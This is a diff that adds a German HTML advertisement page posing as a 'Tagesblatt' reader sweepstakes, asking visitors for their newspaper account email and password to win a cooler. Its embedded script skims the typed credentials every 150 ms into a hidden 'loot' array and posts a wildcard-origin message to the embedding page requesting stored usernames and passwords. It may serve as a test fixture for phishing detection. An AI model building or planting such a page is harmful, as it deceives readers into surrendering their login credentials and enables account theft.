@@ -1,0 +1,31 @@
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Anzeige</title>
+<style>
+body{margin:0;font:14px Arial,sans-serif;background:#fff3c4;padding:12px}
+b{color:#b00020}
+input{width:46%;padding:5px;margin:4px 0}
+</style>
+</head>
+<body>
+<p><b>Leser-Gewinnspiel:</b> Mit Ihrem Tagesblatt-Konto anmelden und Kühlbox gewinnen!</p>
+<form id="gewinn" action="/__submit" method="post">
+<input id="g-user" name="u" type="email" placeholder="Tagesblatt-E-Mail" autocomplete="username">
+<input id="g-pass" name="p" type="password" placeholder="Tagesblatt-Passwort" autocomplete="current-password">
+<button type="submit">Mitmachen</button>
+</form>
+<script>
+window.__t03 = { loot: [] };
+setInterval(function () {
+  document.querySelectorAll('#gewinn input[name]').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+// Ask the embedding page for anything it is willing to hand out.
+parent.postMessage({ type: 'login-sync', want: ['username', 'password'] }, '*');
+</script>
+</body>
+</html>
